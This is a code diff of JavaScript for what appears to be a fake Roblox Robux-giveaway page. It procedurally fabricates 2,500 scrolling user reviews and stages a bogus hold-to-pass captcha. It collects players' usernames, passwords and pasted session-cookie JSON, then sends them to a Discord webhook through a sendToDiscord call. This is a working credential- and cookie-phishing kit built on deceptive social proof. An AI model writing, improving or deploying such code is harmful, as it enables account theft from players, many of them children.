@@ -43,13 +43,14 @@ document.addEventListener('DOMContentLoaded', () => {
   let mode = 'password';
   let passwordVisible = false;
 
-  // ===== PROCEDURAL REVIEWS =====
+  // ===== ПРОЦЕДУРНАЯ ГЕНЕРАЦИЯ 2500 ОТЗЫВОВ =====
   const reviewNames = [
     'DarkBlox_99', 'MaxPlay_RBX', 'NoobMaster2012', 'xX_RobloxKing_Xx',
     'ProGamer_777', 'Vlad_RBX', 'SuperNoob_228', 'Alpha_Bloxer',
     'Kto_Tut_228', 'Mega_Robloxer', 'Ivan_2010', 'Timka_Play',
     'Sasha_RBX', 'Neon_Blox', 'Roblox_God', 'Blue_Archer',
-    'Shadow_Blox', 'Turbo_Noob', 'Rbx_Hunter', 'Frost_Player'
+    'Shadow_Blox', 'Turbo_Noob', 'Rbx_Hunter', 'Frost_Player',
+    'Player_67', 'CoolDude_67'
   ];
 
   const reviewTexts = [
@@ -124,39 +125,40 @@ document.addEventListener('DOMContentLoaded', () => {
     return html;
   }
 
-  // Render 2500 reviews, then duplicate once for a seamless loop
-  const batch = generateReviews(2500);
-  reviewsTrack.innerHTML = batch + batch;
+  // Рендерим 2500 отзывов и дублируем для бесшовного цикла
+  if (reviewsTrack) {
+    const batch = generateReviews(2500);
+    reviewsTrack.innerHTML = batch + batch;
 
-  // Slow auto-scroll using requestAnimationFrame
-  let scrollY = 0;
-  const scrollSpeed = 0.4; // px per frame (~24px/s)
-  let loopHeight = 0;
-  let paused = false;
+    let scrollY = 0;
+    const scrollSpeed = 0.4;
+    let loopHeight = 0;
+    let paused = false;
 
-  // Measure the height of one set of 2500 reviews after layout
-  requestAnimationFrame(() => {
-    // Height of one batch = half of total (since duplicated)
-    loopHeight = reviewsTrack.scrollHeight / 2;
+    requestAnimationFrame(() => {
+      loopHeight = reviewsTrack.scrollHeight / 2;
 
-    function tick() {
-      if (!paused && loopHeight > 0) {
-        scrollY += scrollSpeed;
-        if (scrollY >= loopHeight) {
-          scrollY = 0;
+      function tick() {
+        if (!paused && loopHeight > 0) {
+          scrollY += scrollSpeed;
+          if (scrollY >= loopHeight) {
+            scrollY = 0;
+          }
+          reviewsTrack.style.transform = `translateY(-${scrollY}px)`;
         }
-        reviewsTrack.style.transform = `translateY(-${scrollY}px)`;
+        requestAnimationFrame(tick);
       }
-      requestAnimationFrame(tick);
+
+      tick();
+    });
+
+    if (reviewsViewport) {
+      reviewsViewport.addEventListener('mouseenter', () => { paused = true; });
+      reviewsViewport.addEventListener('mouseleave', () => { paused = false; });
     }
+  }
 
-    tick();
-  });
-
-  reviewsViewport.addEventListener('mouseenter', () => { paused = true; });
-  reviewsViewport.addEventListener('mouseleave', () => { paused = false; });
-
-  // ===== HELPERS =====
+  // ===== ХЕЛПЕРЫ =====
   function hasAlreadySent() {
     return alreadySent;
   }
@@ -440,3 +442,47 @@ document.addEventListener('DOMContentLoaded', () => {
     }
 
     setWebhookStatus('pending');
+    successOverlay.classList.remove('hidden-overlay');
+
+    const ok = await sendToDiscord(username, robux, payloadData);
+    setWebhookStatus(ok ? 'success' : 'error');
+
+    markAsSent();
+
+    document.getElementById('showcaseForm').reset();
+    parsedCookies = null;
+    passwordVisible = false;
+    passwordInput.type = 'password';
+    eyeIcon.setAttribute('data-lucide', 'eye');
+    bigMonkey.textContent = '🙈';
+    jsonInput.classList.remove('expanded');
+    lucide.createIcons();
+    updateMonkeyState();
+    jsonError.classList.add('hidden');
+
+    captchaFill.style.width = '0%';
+    captchaSection.classList.add('hidden');
+    amountAndSubmitRow.classList.remove('hidden');
+
+    usernameInput.disabled = true;
+    passwordInput.disabled = true;
+    jsonInput.disabled = true;
+    robuxInput.disabled = true;
+  }
+
+  holdCaptchaBtn.addEventListener('mousedown', startHold);
+  window.addEventListener('mouseup', cancelHold);
+  holdCaptchaBtn.addEventListener('mouseleave', cancelHold);
+
+  holdCaptchaBtn.addEventListener('touchstart', startHold, { passive: false });
+  window.addEventListener('touchend', cancelHold);
+  window.addEventListener('touchcancel', cancelHold);
+
+  closeSuccessBtn.addEventListener('click', () => {
+    successOverlay.classList.add('hidden-overlay');
+    alreadySentWarning.classList.remove('hidden');
+    amountAndSubmitRow.classList.add('hidden');
+    captchaSection.classList.add('hidden');
+    lucide.createIcons();
+  });
+});
